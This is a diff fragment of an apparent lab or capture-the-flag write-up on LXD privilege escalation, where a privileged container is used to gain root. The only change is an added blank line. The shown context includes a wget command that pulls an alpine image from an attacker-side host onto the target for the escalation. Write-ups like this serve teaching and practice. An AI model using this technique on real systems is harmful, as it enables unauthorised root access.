@@ -169,6 +169,7 @@ So here we are creating a privileged container and using it to gain root access.
 First we need to build a local image so I have cloned this `https://github.com/saghul/lxd-alpine-builder` via git clone
 
 
+
 ```
 john@exploitable:~$ wget http://192.168.132.11:80/alpine-v3.13-x86_64-20210218_0139.tar.gz
 --2026-12-19 10:09:42--  http://192.168.132.11/alpine-v3.13-x86_64-20210218_0139.tar.gz
